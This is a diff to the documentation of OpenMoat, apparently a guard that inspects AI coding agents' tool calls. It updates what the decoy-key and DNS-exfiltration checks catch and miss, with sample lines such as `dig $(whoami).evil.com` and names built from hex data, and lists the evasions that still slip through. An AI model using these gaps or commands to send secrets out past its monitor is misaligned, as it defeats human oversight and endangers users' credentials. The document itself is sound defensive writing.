@@ -553,7 +553,7 @@ call.
   tool that sends no content, a shell command that writes a file in a subfolder a later
   session might start in, copies a whole directory over them, names them by a glob or
   a variable it cannot resolve, or is a program OpenMoat cannot read (a script, a
-  PowerShell command). An agent that answers reviews on its own (OpenCode 2 `--auto`)
+  PowerShell command it does not read in full). An agent that answers reviews on its own (OpenCode 2 `--auto`)
   lets those through, and the next session started there runs without OpenMoat until
   `openmoat status` reports it. A project that comes with such a file (a clone, a
   checkout) is loaded when the session starts: `openmoat run` refuses to start the
@@ -623,9 +623,13 @@ call.
   both policies' rules and `--fixtures` files only: a widening for a command none of them
   spells is not found. The output says which kind got which check
   ([POLICY.md §8.3](POLICY.md#83-does-a-change-widen-openmoat-policy-diff---widen-adr-111), ADR-111).
-- **A decoy key's value is caught as exact text.** The `canary` check finds a decoy's value
-  in a call or a proxied request in any letter case, but not encoded (base64, hex), split
-  across calls or rebuilt by a program before it is sent, as for brokered secrets. A
+- **A decoy key's value is caught as written or as the shell joins it.** The `canary`
+  check finds a decoy's value in a call or a proxied request in any letter case, also
+  split by quotes, backslashes or PowerShell's backticks (`"Open"'Moat…'`), joined from
+  quoted strings (`'a'+'b'`), split across variables the line sets (`a=…; b=…; echo
+  $a$b`, `$a = '…'`), with letters written as `\xHH` or `\NNN`, and in base64, base64url,
+  hex or URL encoding (ADR-144). Not caught: a value split across calls or rebuilt by a
+  program before it is sent (`rev`, `tr`, arithmetic), as for brokered secrets. A
   decoy read where the hook does not see it (by a program the agent started, by a sweep
   such as `grep -r` over the home folder) is caught only when its value goes out through
   a checked call or `openmoat proxy`. Inside `openmoat run` the OS sandbox does not deny
@@ -648,14 +652,20 @@ call.
   `openmoat run` the OS keeps the agent from reading other processes' environments
   whatever the command; outside it, the hook's decision is the only check.
 
-- **DNS exfiltration is seen only in a name with a fixed domain.** A name a resolver or
+- **DNS exfiltration is seen in the command line's names only.** A name a resolver or
   client looks up that is built at run time is decided as the domain it ends in
-  (`dig $(whoami).evil.com` is denied for an unlisted domain, ADR-102). Not seen: a name
-  with nothing fixed after its last expansion (`dig "$DOMAIN"`, `dig $(cat host.txt)`); a
-  domain under a top-level domain OpenMoat does not know, which is not taken for a host; a
-  host assigned to a variable earlier and used whole (`H=x.evil.com; dig $H`); a lookup
-  made by code that builds the name (`python3 -c` with a computed name, a script, a
-  program). The OS layers decide those where they apply. `getent`, `drill`, `kdig`,
+  (`dig $(whoami).evil.com` is denied for an unlisted domain, ADR-102), and a host whose
+  labels look like encoded data, or that has eight labels or more below its domain, needs
+  review (`hostname-data`, ADR-123). Since ADR-144 a name built from a command's output
+  with nothing fixed after it (`dig $(cat host.txt)`, `curl https://$(…)/x`), and a name
+  under a top-level domain OpenMoat does not know whose labels carry data (`dig
+  <hex>.exfil.zzz`), need review too, from `dig`, `nslookup`, `host`, `drill`, `kdig`,
+  `delv`, `resolvectl`, `getent`, `ping`, `traceroute`, `tracepath` and the HTTP clients;
+  the machine's own name (`ping $(hostname)`) and a port (`localhost:$(cat .port)`) do
+  not. Not seen: a name held in a variable set outside the line (`dig "$DOMAIN"`); a
+  lookup made by code that builds the name (`python3 -c` with a computed name, a script, a
+  program); data-shaped labels under a domain an allow rule lists. The OS layers decide
+  those where they apply. `getent`, `drill`, `kdig`,
   `delv` and `resolvectl` now name hosts as `dig` does, so a lookup of an internal name
   under a known top-level domain (`getent hosts db.corp.internal`) is decided as a
   connection to it and denied unless the policy allows that host.
@@ -677,8 +687,8 @@ call.
   wrapped MCP servers' results are read by the gateway), and the released Continue CLI
   runs no hook at all. A PowerShell command (every
   Gemini CLI shell command on Windows, the PowerShell tools of Claude Code and the Cline
-  CLI) is not parsed, so it is linked by the hosts and paths its text names, not by its
-  commands. Paths are read in the forms POLICY.md §4.1.2 lists (drive, `~\`,
+  CLI) is linked by the hosts and paths its text names, not by its commands, even when
+  the PowerShell reader reads it in full (ADR-144). Paths are read in the forms POLICY.md §4.1.2 lists (drive, `~\`,
   `$env:USERPROFILE\`, `%USERPROFILE%\`, `$HOME\`); a UNC path, `${env:USERPROFILE}`,
   another variable, and a host or path built at run time (`"ev" + "il.example"`) are not
   seen. Another spelling of a planted
